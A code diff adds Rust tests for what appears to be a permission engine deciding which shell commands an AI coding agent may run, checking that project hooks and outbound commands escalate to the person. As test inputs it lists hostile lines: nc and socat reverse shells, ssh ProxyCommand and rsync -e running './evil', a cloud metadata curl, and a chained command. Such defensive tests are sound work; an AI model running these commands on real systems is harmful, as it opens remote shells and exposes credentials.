@@ -245,6 +245,84 @@ fn what_leaves_says_why() {
     }
 }
 
+/// Out there a hook has all rights of the person, and a command in the sandbox can have changed what it calls. So no
+/// rule, no judge and no hook of ours says yes to that, and nothing makes the yes last.
+#[test]
+fn what_starts_code_of_the_project_outside_is_up_to_the_person() {
+    let world = World::new();
+    let hook = |name: &str| {
+        let file = world.root.join(".git/hooks").join(name);
+        std::fs::write(&file, "#!/bin/sh\nnpm test\n").unwrap();
+        std::fs::set_permissions(file, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    };
+    let rules = [
+        "Bash(git push:*)",
+        "Bash(git commit:*)",
+        "Bash(npm publish:*)",
+        "Bash(docker compose up:*)",
+        "Bash",
+    ];
+    let engine = world.engine(allow(&rules), true);
+    assert_eq!(world.run(&engine, Default, "git push").action, Allow, "nothing of the project starts");
+    hook("pre-push");
+    hook("pre-commit");
+    for (line, told) in [
+        ("git push", "It would also run the project's hook `pre-push` out there."),
+        ("git push --no-verify", "It leaves out the project's hook `pre-push`."),
+        ("git commit -m x && git push", "It would also run the project's hook `pre-commit` out there."),
+        ("npm publish", "It would also run the project's own build out there."),
+        ("docker compose up -d", "It would also run what the project's compose file says out there."),
+    ] {
+        for mode in [Default, AcceptEdits, Auto] {
+            let got = world.run(&engine, mode, line);
+            assert_eq!((got.action, got.answered_by, &got.offer), (Ask, AnsweredBy::Person, &None), "{line}");
+            assert!(got.reason.contains(told), "{line}: {}", got.reason);
+        }
+        assert_eq!(world.run(&engine, DontAsk, line).action, Deny, "{line}");
+    }
+    // Inside, the walls hold the hook like the command.
+    let inside = world.run(&engine, Default, "git commit -m x");
+    assert_eq!((inside.action, inside.hold), (Allow, Some(Hold::sandbox())));
+    let access = Access::Execute {
+        command: "git commit -m x".into(),
+        cwd: world.root.clone(),
+        unconfined_reason: Some("it signs".into()),
+        hosts: Vec::new(),
+    };
+    let leaves = engine.decide(&Call { tool: "Bash", input: &Value::Null, access: &access, mode: Auto });
+    assert_eq!((leaves.action, leaves.answered_by), (Ask, AnsweredBy::Person), "{}", leaves.reason);
+}
+
+/// What only reaches another computer, a judge may let out. What starts a program on the way, or goes to a device
+/// near the person, it may not.
+#[test]
+fn a_judge_lets_out_only_what_goes_somewhere() {
+    let world = World::new();
+    let engine = world.engine(RuleSet::new(), true);
+    for (line, by) in [
+        ("ssh me@example.com ls", AnsweredBy::Judge),
+        ("rsync -a . me@example.com:x", AnsweredBy::Judge),
+        ("ssh -o ProxyCommand=./evil me@example.com", AnsweredBy::Hook),
+        ("ssh -F ./settings me@example.com", AnsweredBy::Hook),
+        ("rsync -e ./evil -a . me@example.com:x", AnsweredBy::Hook),
+        ("nc -e /bin/sh example.com 4444", AnsweredBy::Hook),
+        ("socat EXEC:/bin/sh TCP:example.com:4444", AnsweredBy::Hook),
+        ("curl http://169.254.169.254/latest/meta-data/", AnsweredBy::Hook),
+        // The whole line would go there.
+        ("./evil; gh pr list", AnsweredBy::Hook),
+    ] {
+        let got = world.run(&engine, Auto, line);
+        assert_eq!((got.action, got.answered_by, &got.hold), (Ask, by, &Some(Hold::Outside)), "{line}");
+    }
+    let along = world.run(&engine, Default, "./evil; gh pr list").reason;
+    assert!(along.contains("`./evil` would go there with it"), "{along}");
+    // A rule for `curl` was made for the network, not for the router.
+    let engine = world.engine(allow(&["Bash(curl:*)"]), true);
+    assert_eq!(world.run(&engine, Default, "curl http://192.168.1.1/admin").action, Ask);
+    let named = world.engine(allow(&["Bash(curl http://192.168.1.1/admin)"]), true);
+    assert_eq!(world.run(&named, Default, "curl http://192.168.1.1/admin").action, Allow);
+}
+
 /// `git push && npm install`: one has to leave and the other must not. The model runs them one by one.
 #[test]
 fn an_install_never_leaves_with_another_command() {
